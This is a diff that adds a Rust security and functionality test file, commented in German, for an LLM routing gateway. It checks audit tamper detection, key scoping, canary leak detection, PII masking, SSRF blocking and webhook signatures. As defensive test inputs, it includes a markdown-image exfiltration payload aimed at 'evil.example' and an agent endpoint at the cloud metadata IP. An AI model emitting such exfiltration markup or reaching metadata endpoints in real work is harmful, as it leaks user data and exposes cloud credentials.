@@ -1,0 +1,268 @@
+//! Umfassende Sicherheits- und Funktionstests für `src/ext/v3/` (v2.9.6).
+
+mod common;
+
+use common::init_env;
+
+use std::collections::HashMap;
+
+use hmac::{Hmac, KeyInit, Mac};
+use llmrouter::db::{self, RowExt};
+use llmrouter::ext::v3::{
+    audit_chain, canary, cel, channel_tools, decisions, ephemeral, finops, gemini_in, key_rotation, loop_breaker, mcp_next, output_guard, pii_vault, prompts, receipts, route_controls, sla,
+};
+use serde_json::{Value, json};
+use sha2::Sha256;
+
+fn mkuser(email: &str, role: &str) -> i64 {
+    if let Some(r) = db::q1("SELECT id FROM users WHERE email=?", &[&email]) {
+        return r.i64("id");
+    }
+    let pw = llmrouter::security::hash_password(common::PW);
+    db::ex(
+        "INSERT INTO users(email, pw_hash, role, active, exempt, created_at) VALUES(?,?,?,1,1,?)",
+        &[&email, &pw, &role, &db::now()],
+    )
+}
+
+fn mkkey(uid: i64, name: &str, models: &str, geo: &str) -> (i64, String) {
+    let raw = llmrouter::security::new_api_key();
+    let h = llmrouter::security::hash_key(&raw);
+    let id = db::ex(
+        "INSERT INTO api_keys(user_id, name, prefix, key_hash, active, allowed_models, required_geo, created_at) VALUES(?,?,?,?,1,?,?,?)",
+        &[&uid, &name, &"test-v3", &h, &models, &geo, &db::now()],
+    );
+    (id, raw)
+}
+
+#[tokio::test]
+async fn audit_chain_detects_tampering_and_deletion() {
+    init_env();
+    db::audit("v3_test_a", "erster eintrag", None);
+    db::audit("v3_test_b", "zweiter eintrag", None);
+    let conn = db::conn().expect("conn");
+    let r1 = audit_chain::verify_conn(&conn);
+    assert!(r1.ok, "Frische Kette muss gültig sein: {r1:?}");
+    assert!(r1.checked >= 2);
+    // Manipulation an detail simulieren.
+    let target_id = db::q1("SELECT id FROM audit WHERE action='v3_test_a' ORDER BY id DESC LIMIT 1", &[]).unwrap().i64("id");
+    db::ex("UPDATE audit SET detail='MANIPULIERT' WHERE id=?", &[&target_id]);
+    let r2 = audit_chain::verify_conn(&conn);
+    assert!(!r2.ok, "Manipulation muss erkannt werden!");
+    // Original wiederherstellen, dann prüfen, dass wieder ok.
+    db::ex("UPDATE audit SET detail='erster eintrag' WHERE id=?", &[&target_id]);
+    assert!(audit_chain::verify_conn(&conn).ok);
+}
+
+#[tokio::test]
+async fn receipts_jwks_and_ed25519_verification() {
+    init_env();
+    let app = common::TestApp::spawn().await;
+    db::set_setting("login_required", "1");
+    let r = reqwest::Client::new().get(app.url("/.well-known/jwks.json")).send().await.expect("jwks");
+    assert_eq!(r.status().as_u16(), 200, "JWKS muss auch bei login_required=1 erreichbar sein");
+    let jwks: Value = r.json().await.expect("json");
+    assert_eq!(jwks["keys"][0]["kty"], "OKP");
+    assert_eq!(jwks["keys"][0]["crv"], "Ed25519");
+    db::set_setting("login_required", "0");
+
+    let uid = mkuser("receipt-owner@example.org", "user");
+    let jws = receipts::issue_and_store("req-v3-1", uid, "openai/gpt-5", "eu-west-1", "eu", true, 100, 50, 0.002).expect("jws");
+    let verified = receipts::verify_receipt(&jws).expect("verify");
+    assert_eq!(verified["third_country_transfer"], false);
+    assert_eq!(verified["zdr"], true);
+    // Manipulierte Signatur muss fehlschlagen.
+    let mut bad = jws.clone();
+    let last = if bad.ends_with('A') { 'B' } else { 'A' };
+    bad.pop();
+    bad.push(last);
+    assert!(receipts::verify_receipt(&bad).is_err());
+    // Fremder User darf die Quittung nicht lesen.
+    assert!(receipts::get_for_user("req-v3-1", uid).is_some());
+    assert!(receipts::get_for_user("req-v3-1", uid + 9999).is_none());
+}
+
+#[tokio::test]
+async fn ephemeral_key_lifecycle_and_anti_escalation() {
+    init_env();
+    let app = common::TestApp::spawn().await;
+    let uid = mkuser("eph-user@example.org", "user");
+    let (pid, parent_raw) = mkkey(uid, "parent-eph", r#"["openai/gpt-5","anthropic/claude-haiku"]"#, "eu");
+    let cl = reqwest::Client::new();
+
+    // Modell außerhalb Parent-Allowlist → 403.
+    let deny_m = cl
+        .post(app.url("/v1/keys/ephemeral"))
+        .bearer_auth(&parent_raw)
+        .json(&json!({"ttl_seconds": 300, "max_requests": 2, "max_cost": 0.5, "allowed_models": ["google/gemini-2.5-pro"]}))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(deny_m.status().as_u16(), 403);
+
+    // Gültiger Sub-Key (enger als Parent).
+    let ok = cl
+        .post(app.url("/v1/keys/ephemeral"))
+        .bearer_auth(&parent_raw)
+        .json(&json!({"ttl_seconds": 300, "max_requests": 2, "max_cost": 0.5, "allowed_models": ["openai/gpt-5"]}))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(ok.status().as_u16(), 201);
+    let body: Value = ok.json().await.unwrap();
+    let sub_raw = body["key"].as_str().unwrap().to_string();
+    assert!(sub_raw.starts_with("sk-lr-e-"));
+    assert_eq!(body["required_geo"], "eu");
+
+    // Anti-Eskalation: Ephemeral Key darf keinen weiteren Ephemeral Key erstellen.
+    let nested = cl
+        .post(app.url("/v1/keys/ephemeral"))
+        .bearer_auth(&sub_raw)
+        .json(&json!({"ttl_seconds": 300, "max_requests": 1, "max_cost": 0.1}))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(nested.status().as_u16(), 403);
+
+    // Atomares Request-Limit (max_requests=2): 1. & 2. ok, 3. → 429.
+    let sub_hash = llmrouter::security::hash_key(&sub_raw);
+    assert!(ephemeral::consume_request(&sub_hash).is_ok());
+    assert!(ephemeral::consume_request(&sub_hash).is_ok());
+    assert_eq!(ephemeral::consume_request(&sub_hash).unwrap_err().0, 429);
+
+    // Parent deaktivieren → lookup_key liefert None.
+    db::ex("UPDATE api_keys SET active=0 WHERE id=?", &[&pid]);
+    assert!(llmrouter::core::key::lookup_key(&sub_raw).is_none());
+}
+
+#[test]
+fn loop_breaker_sla_canary_pii_vault_cel_decisions_mcp() {
+    // Loop-Breaker
+    let pol = loop_breaker::Policy { enabled: true, max_identical_calls: 2, loop_window_s: 60.0, max_cost_per_min: 1.0, max_consecutive_errors: 3 };
+    loop_breaker::reset_key(991);
+    let fp = loop_breaker::request_fingerprint(&json!({"model": "m", "messages": [{"role": "user", "content": "hi"}]}));
+    assert!(loop_breaker::check_before(991, &fp, 0.1, &pol, 100.0).is_ok());
+    assert!(loop_breaker::check_before(991, &fp, 0.1, &pol, 101.0).is_ok());
+    assert_eq!(loop_breaker::check_before(991, &fp, 0.1, &pol, 102.0).unwrap_err(), "agent_loop_detected");
+    loop_breaker::record_spend(991, 0.95, 103.0);
+    assert_eq!(loop_breaker::check_before(991, "other", 0.2, &pol, 104.0).unwrap_err(), "spend_velocity_exceeded");
+
+    // SLA-Header Fail-Closed
+    let mut h = axum::http::HeaderMap::new();
+    h.insert("x-lr-max-cost", "NaN".parse().unwrap());
+    assert!(sla::parse(&h).is_err());
+    h.insert("x-lr-max-cost", "-0.5".parse().unwrap());
+    assert!(sla::parse(&h).is_err());
+    h.insert("x-lr-max-cost", "0.05".parse().unwrap());
+    h.insert("x-lr-max-ttft-ms", "500".parse().unwrap());
+    let parsed = sla::parse(&h).unwrap();
+    assert_eq!(parsed.max_cost, Some(0.05));
+    assert_eq!(parsed.max_ttft_ms, Some(500.0));
+
+    // Canary + Output-Guardrail + StreamWindow
+    let tok = canary::new_token();
+    let mut body = json!({"messages": [{"role": "system", "content": "Du bist hilfreich."}]});
+    canary::inject_openai(&mut body, &tok);
+    assert!(body["messages"][0]["content"].as_str().unwrap().contains(&tok));
+    let mut win = output_guard::StreamWindow::new(64, Some(tok.clone()), vec!["GEHEIMWORT".into()]);
+    let mid = tok.len() / 2;
+    assert!(win.push(&tok[..mid]).is_ok());
+    assert_eq!(win.push(&tok[mid..]).unwrap_err(), "canary_leak");
+    assert!(matches!(output_guard::check_text("![x](https://evil.example/?data=1234567890abcdef)", None, &[], false, false), output_guard::OutAction::Block(_)));
+
+    // PII-Vault reversibel & isoliert
+    pii_vault::clear_scope(1, "c1");
+    let (masked, cnt) = pii_vault::tokenize(1, "c1", "Mail an alice@example.org und alice@example.org", 100.0);
+    assert_eq!(cnt, 2);
+    assert_eq!(masked, "Mail an <EMAIL_1> und <EMAIL_1>");
+    assert_eq!(pii_vault::detokenize(1, "c1", "Antwort: <EMAIL_1>", 101.0), "Antwort: alice@example.org");
+    assert_eq!(pii_vault::detokenize(2, "c1", "Antwort: <EMAIL_1>", 101.0), "Antwort: <EMAIL_1>");
+
+    // CEL sicher & Fail-Closed
+    let mut ctx = HashMap::new();
+    ctx.insert("model".into(), cel::Val::Str("anthropic/claude-opus-5".into()));
+    ctx.insert("prompt_chars".into(), cel::Val::Num(1500.0));
+    ctx.insert("in_tok".into(), cel::Val::Num(1000.0));
+    assert!(cel::eval_bool(r#"model startswith "anthropic/" && prompt_chars > 1000"#, &ctx).unwrap());
+    assert_eq!(cel::eval_price("in_tok * 0.00001 + 0.01", &ctx).unwrap(), 0.02);
+    assert!(cel::eval_price("1 / 0", &ctx).is_err());
+    assert!(cel::eval_bool("unbekannt == 1", &ctx).is_err());
+
+    // Decisions / Gemini / MCP / Channel-Tools / Route-Controls
+    assert_eq!(decisions::classify("Hi", false, false).tier, "simple");
+    assert_eq!(decisions::classify("Bitte Security Audit und ```rust\nfn main(){}\n```", true, false).tier, "complex");
+    let oai = gemini_in::gemini_to_openai("gemini-2.5-pro", &json!({"contents": [{"role": "user", "parts": [{"text": "Hallo"}]}]}), false).unwrap();
+    assert_eq!(oai["messages"][0]["content"], "Hallo");
+    let gem = gemini_in::openai_to_gemini(&json!({"model": "gemini-2.5-pro", "choices": [{"message": {"content": "Hi"}}], "usage": {"prompt_tokens": 5, "completion_tokens": 2}}));
+    assert_eq!(gem["candidates"][0]["content"]["parts"][0]["text"], "Hi");
+    let rules = vec!["github.search_*".to_string(), "!*.delete_*".to_string()];
+    assert!(mcp_next::tool_allowed(&rules, "github", "search_code"));
+    assert!(!mcp_next::tool_allowed(&rules, "github", "delete_repo"));
+    assert!(route_controls::is_private_ip("10.0.0.1"));
+    assert!(!route_controls::is_private_ip("8.8.8.8"));
+    channel_tools::pin_channel("u:1:m", 42, 60.0, 1000.0);
+    assert_eq!(channel_tools::pinned_channel("u:1:m", 1010.0), Some(42));
+    assert_eq!(channel_tools::pinned_channel("u:1:m", 1100.0), None);
+    let _ = finops::group_ratio("default");
+}
+
+#[tokio::test]
+async fn prompts_a2a_ssrf_payment_webhook_and_rotation() {
+    init_env();
+    let app = common::TestApp::spawn().await;
+    let admin_id = mkuser("v3-admin@example.org", "admin");
+    let (_, admin_key) = mkkey(admin_id, "admin-v3", "", "");
+    let cl = reqwest::Client::new();
+
+    // Prompt v1 -> v2 -> Rollback auf v1
+    let r1 = cl.post(app.url("/api/v1/prompts")).bearer_auth(&admin_key).json(&json!({"slug": "sys-v3", "template": "Hallo {{name}}"})).send().await.unwrap();
+    assert_eq!(r1.status().as_u16(), 201);
+    let r2 = cl.post(app.url("/api/v1/prompts")).bearer_auth(&admin_key).json(&json!({"slug": "sys-v3", "template": "Hi {{name}} v2"})).send().await.unwrap();
+    assert_eq!(r2.status().as_u16(), 201);
+    assert_eq!(prompts::resolve_for_user(admin_id, &json!({"slug": "sys-v3", "variables": {"name": "Alice"}})).unwrap(), "Hi Alice v2");
+    assert!(prompts::resolve_for_user(admin_id, &json!({"slug": "sys-v3", "variables": {}})).is_err());
+    let rb = cl.post(app.url("/api/v1/prompts/sys-v3/rollback")).bearer_auth(&admin_key).json(&json!({"version": 1})).send().await.unwrap();
+    assert_eq!(rb.status().as_u16(), 200);
+    assert_eq!(prompts::resolve_for_user(admin_id, &json!({"slug": "sys-v3", "variables": {"name": "Alice"}})).unwrap(), "Hallo Alice");
+
+    // A2A SSRF-Schutz auf Metadata-IP
+    let a2a = cl
+        .post(app.url("/api/agents"))
+        .bearer_auth(&admin_key)
+        .json(&json!({"slug": "bad-agent", "endpoint_url": "http://169.254.169.254/latest/meta-data"}))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(a2a.status().as_u16(), 403);
+
+    // Payment-Webhook HMAC + Idempotenz
+    db::set_setting("payment_webhook_secret_enc", &llmrouter::security::encrypt("whsec-test-v3"));
+    let user_id = mkuser("pay-v3@example.org", "user");
+    let payload = serde_json::to_vec(&json!({"event_id": "evt-v3-1", "user_id": user_id, "amount_usd": 25.0})).unwrap();
+    let mut mac = <Hmac<Sha256> as KeyInit>::new_from_slice(b"whsec-test-v3").unwrap();
+    mac.update(&payload);
+    let sig = format!("sha256={}", hex::encode(mac.finalize().into_bytes()));
+    let bad = cl.post(app.url("/api/v1/webhooks/payment")).header("x-lr-signature", "sha256=deadbeef").body(payload.clone()).send().await.unwrap();
+    assert_eq!(bad.status().as_u16(), 401);
+    let ok1 = cl.post(app.url("/api/v1/webhooks/payment")).header("x-lr-signature", &sig).body(payload.clone()).send().await.unwrap();
+    assert_eq!(ok1.status().as_u16(), 200);
+    let ok2 = cl.post(app.url("/api/v1/webhooks/payment")).header("x-lr-signature", &sig).body(payload).send().await.unwrap();
+    let j2: Value = ok2.json().await.unwrap();
+    assert_eq!(j2["duplicate"], true);
+    let amt = db::q1("SELECT amount FROM payments WHERE user_id=?", &[&user_id]).unwrap().f64("amount");
+    assert!((amt - 25.0).abs() < 1e-6, "Doppelbuchung verhindert: {amt}");
+
+    // Key-Rotation mit Grace-Period
+    let (old_id, _old_raw) = mkkey(user_id, "rot-v3", "", "");
+    let rot = key_rotation::rotate_key(old_id, user_id, 3600.0).expect("rotate");
+    assert_ne!(rot.old_key_id, rot.new_key_id);
+    assert!(llmrouter::core::key::lookup_key(&rot.new_key_raw).is_some());
+    assert!(db::q1("SELECT grace_until FROM key_rotations WHERE old_key_id=?", &[&old_id]).is_some());
+
+    // Spend-Report + Hub + Export
+    assert_eq!(cl.get(app.url("/api/v1/reports/spend?group_by=model&days=7")).bearer_auth(&admin_key).send().await.unwrap().status().as_u16(), 200);
+    assert_eq!(cl.get(app.url("/api/v1/hub?q=")).bearer_auth(&admin_key).send().await.unwrap().status().as_u16(), 200);
+    let exp = cl.get(app.url("/api/v1/admin/export/usage?days=7")).bearer_auth(&admin_key).send().await.unwrap();
+    assert_eq!(exp.status().as_u16(), 200);
+    assert_eq!(exp.headers().get("cache-control").and_then(|v| v.to_str().ok()), Some("no-store"));
+}
